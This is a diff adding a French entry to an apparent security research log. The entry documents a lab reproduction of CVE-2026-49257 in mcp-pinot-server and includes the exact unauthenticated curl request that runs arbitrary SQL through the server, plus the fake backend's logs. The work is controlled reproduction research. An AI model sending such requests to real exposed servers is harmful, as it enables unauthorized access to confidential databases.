@@ -94,6 +94,53 @@ commencer à construire la première cible vulnérable. **Atteint et dépassé �
 - Exécution de deux conteneurs en parallèle sur le même réseau isolé, ports distincts
 - Documentation d'une preuve expérimentale reproductible avec requêtes exactes et logs
 
+## Preuve expérimentale — CVE-2026-49257 (2026-09-08)
+
+**Cible :** `mcp-pinot-server==3.0.1`, conteneur `sentinel-target-pinot-vuln`
+**Outil de preuve :** faux serveur Pinot (`sentinel-fake-pinot`), simulant Apache Pinot
+sur le port 9000 du réseau Docker isolé `mcp-sentinel-net`
+
+**Chaîne de preuve complète (3 maillons) :**
+
+**Maillon 1 — Absence d'authentification (condition nécessaire) :**
+Requête `initialize` sans jeton d'authentification → `200 OK`, session créée.
+mcp-pinot n'applique aucune vérification d'identité avant d'accorder une session.
+
+**Maillon 2 — Exposition de l'ensemble des outils admin :**
+Requête `tools/list` avec la session obtenue sans auth → 15 outils exposés dont :
+`read_query` (SQL SELECT), `create_schema`, `update_schema`, `create_table_config`,
+`update_table_config` — accès administrateur complet à Apache Pinot.
+
+**Maillon 3 — Confused deputy confirmé par les logs :**
+Requête `tools/call` → `read_query` avec SQL arbitraire, sans authentification :
+```
+curl -X POST http://127.0.0.1:8080/mcp
+  -H "mcp-session-id: <session_obtenue_sans_auth>"
+  -d '{"method":"tools/call","params":{"name":"read_query",
+       "arguments":{"query":"SELECT * FROM donnees_confidentielles LIMIT 10"}}}'
+```
+Logs `sentinel-fake-pinot` reçus immédiatement :
+```
+⚠️  CONFUSED DEPUTY DÉTECTÉ — 2026-09-08T22:38:51
+mcp-pinot contacte le serveur Pinot EN SON PROPRE NOM
+Méthode : POST
+Chemin  : /query/sql
+User-Agent: python-requests/2.34.2   ← c'est mcp-pinot lui-même, pas l'attaquant
+Corps :
+{
+    "sql": "SELECT * FROM donnees_confidentielles LIMIT 10",
+    "queryOptions": "timeoutMs=60000"
+}
+```
+Réponse retournée à l'attaquant : `[DONNEE_EXFILTREE_VIA_CONFUSED_DEPUTY]`
+
+**Conclusion expérimentale :** La présence de `User-Agent: python-requests/2.34.2`
+dans les logs de fake-pinot prouve que c'est mcp-pinot lui-même (bibliothèque Python)
+qui a contacté "Pinot" — pas l'attaquant directement. L'attaquant a utilisé mcp-pinot
+comme intermédiaire de confiance (deputy) pour exécuter du SQL arbitraire avec les
+credentials Pinot du serveur, auxquels il n'aurait jamais eu accès directement.
+CVE-2026-49257 reproduite dans un environnement contrôlé. CVSS 10.0 justifié.
+
 ## Preuve expérimentale — CVE-2025-66414 (2026-09-07)
 
 **Cible :** serveur MCP maison (`server.js`), SDK `@modelcontextprotocol/sdk@1.23.0`
